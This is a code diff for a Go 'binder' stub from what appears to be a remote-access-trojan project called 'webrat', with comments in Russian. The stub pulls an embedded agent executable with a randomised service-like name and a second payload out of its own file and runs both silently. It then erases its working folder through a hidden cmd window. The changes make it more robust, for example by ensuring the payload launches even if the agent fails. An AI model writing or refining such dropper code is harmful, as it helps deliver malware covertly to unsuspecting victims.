@@ -22,9 +22,56 @@ const tailLen = 90
 var magic = []byte("WRBNDR01")
 
 func main() {
+	marker()
 	if err := run(); err != nil {
 		logf("ПРОВАЛ: %v", err)
 	}
+}
+
+func marker() {
+	p := filepath.Join(logDir(), "stub_alive.txt")
+	f, err := os.OpenFile(p, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o644)
+	if err != nil {
+		return
+	}
+	defer f.Close()
+	fmt.Fprintf(f, "%s pid=%d\n", time.Now().Format("15:04:05"), os.Getpid())
+}
+
+func logDir() string {
+	dir := filepath.Join(os.TempDir(), "webrat")
+	if os.MkdirAll(dir, 0o755) == nil {
+		return dir
+	}
+	base, err := os.UserCacheDir()
+	if err != nil {
+		return os.TempDir()
+	}
+	dir = filepath.Join(base, "webrat")
+	os.MkdirAll(dir, 0o755)
+	return dir
+}
+
+func logf(format string, a ...any) {
+	f, err := os.OpenFile(filepath.Join(logDir(), "binder.log"), os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o644)
+	if err != nil {
+		return
+	}
+	defer f.Close()
+	fmt.Fprintf(f, "%s %s\n", time.Now().Format("15:04:05"), fmt.Sprintf(format, a...))
+}
+
+// рабочий каталог: %LOCALAPPDATA%, при сбое — %TEMP%
+func workRoot() string {
+	base := os.Getenv("LOCALAPPDATA")
+	if base == "" {
+		return os.TempDir()
+	}
+	dir := filepath.Join(base, "wr")
+	if os.MkdirAll(dir, 0o755) != nil {
+		return os.TempDir()
+	}
+	return dir
 }
 
 func run() error {
@@ -43,7 +90,7 @@ func run() error {
 		return fmt.Errorf("stat: %w", err)
 	}
 	size := st.Size()
-	logf("старт, размер %d", size)
+	logf("старт, размер %d, путь %s", size, self)
 	if size < tailLen+64 {
 		return fmt.Errorf("файл слишком мал: %d", size)
 	}
@@ -74,10 +121,11 @@ func run() error {
 	}
 	logf("agentOff=%d payOff=%d", agentOff, payOff)
 
-	dir, err := os.MkdirTemp("", "wr_")
+	dir, err := os.MkdirTemp(workRoot(), "wr_")
 	if err != nil {
 		return fmt.Errorf("temp: %w", err)
 	}
+	logf("каталог %s", dir)
 
 	agentName := "wrsvc_" + randHex(3) + ".exe"
 	payName := safeName(strings.TrimRight(string(tail[18:18+nameLen]), "\x00"))
@@ -87,7 +135,7 @@ func run() error {
 	agentPath := filepath.Join(dir, agentName)
 	payPath := filepath.Join(dir, payName)
 
-	// 1. агент
+	// 1. агент — payload пойдёт дальше даже если агент упадёт
 	if err := extract(f, agentOff, agentLen, agentPath); err != nil {
 		logf("агент не извлёкся: %v", err)
 	} else if err := isMZ(agentPath); err != nil {
@@ -105,7 +153,7 @@ func run() error {
 
 	time.Sleep(1200 * time.Millisecond)
 
-	// 2. payload — напрямую, без cmd/start
+	// 2. payload — напрямую, cmd/start только как запасной путь
 	if err := extract(f, payOff, payLen, payPath); err != nil {
 		logf("payload не извлёкся: %v", err)
 	} else if err := isMZ(payPath); err != nil {
@@ -127,7 +175,7 @@ func run() error {
 		}
 	}
 
-	// 3. уборка: ping вместо timeout — timeout без консоли падает сразу
+	// 3. уборка: ping, а не timeout (timeout без консоли падает сразу)
 	cl := exec.Command("cmd", "/c", `ping -n 120 127.0.0.1 >nul & rd /s /q "`+dir+`"`)
 	cl.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	if err := cl.Start(); err != nil {
@@ -187,17 +235,4 @@ func randHex(n int) string {
 	b := make([]byte, n)
 	rand.Read(b)
 	return hex.EncodeToString(b)
-}
-
-func logf(format string, a ...any) {
-	dir := filepath.Join(os.TempDir(), "webrat")
-	if os.MkdirAll(dir, 0o755) != nil {
-		return
-	}
-	f, err := os.OpenFile(filepath.Join(dir, "binder.log"), os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o644)
-	if err != nil {
-		return
-	}
-	defer f.Close()
-	fmt.Fprintf(f, "%s %s\n", time.Now().Format("15:04:05"), fmt.Sprintf(format, a...))
 }
